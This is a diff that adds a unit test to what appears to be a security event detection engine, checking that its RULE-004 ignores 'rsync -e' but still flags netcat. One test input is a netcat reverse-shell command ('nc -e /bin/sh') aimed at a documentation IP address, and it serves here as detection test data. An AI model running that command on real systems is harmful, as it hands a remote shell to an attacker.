@@ -145,6 +145,20 @@ test('RULE-004 detects encoded PowerShell commands for both executable names and
   }
 });
 
+test('RULE-004 does not mistake rsync -e for netcat while keeping nc -e detection', () => {
+  const store = createStore({ filePath: null });
+  const makeEvent = (commandLine) =>
+    validateAndNormalizeEvent({
+      eventType: 'process_start',
+      source: 'edr',
+      timestamp: '2026-05-01T10:05:00Z',
+      commandLine
+    });
+
+  assert.equal(analyzeEvent(makeEvent('rsync -e "ssh -i key" /tmp/file host:/tmp/file'), store).some((f) => f.ruleId === 'RULE-004'), false);
+  assert.equal(analyzeEvent(makeEvent('nc -e /bin/sh 203.0.113.8 4444'), store).some((f) => f.ruleId === 'RULE-004'), true);
+});
+
 test('CURRENT BEHAVIOUR: threat detection RULE-001 triggers on the 5th auth failure and links all 5 events to the incident', () => {
   const store = createStore({ filePath: null });
   const config = loadConfig({ dataFile: null });
